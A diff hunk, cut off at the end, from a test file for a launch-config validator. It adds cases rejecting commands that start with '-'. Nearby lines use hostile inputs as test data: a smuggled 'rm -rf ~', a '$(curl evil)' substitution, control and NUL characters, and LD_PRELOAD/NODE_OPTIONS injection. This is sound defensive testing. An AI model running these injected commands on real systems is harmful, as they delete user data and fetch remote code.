@@ -40,6 +40,8 @@ test('a Subscription and its child QuotaWindows pass the schema only with every 
   expect(launchConfigProblems({ ...launch, command: 'opencode; rm -rf ~' })).toEqual(['command has a shell metacharacter']);
   expect(launchConfigProblems({ ...launch, command: '$(curl evil)' })).toEqual(['command has a shell metacharacter']);
   expect(launchConfigProblems({ ...launch, command: 'open\u0007code' })).toEqual(['command has a control character']);
+  expect(launchConfigProblems({ ...launch, command: '--help' })).toEqual(['command starts with "-"']);
+  expect(launchConfigProblems({ ...launch, command: '-p' })).toEqual(['command starts with "-"']);
   expect(launchConfigProblems({ ...launch, command: ' ' })).toEqual(['needs a command']);
   expect(launchConfigProblems({ ...launch, args: ['ok', 'nul\0byte'] })).toEqual(['argument 1 has a NUL byte']);
   expect(launchConfigProblems({ ...launch, env: { LD_PRELOAD: '/tmp/x.so', NODE_OPTIONS: '--require x', 'BAD KEY': '1' } })).toEqual([
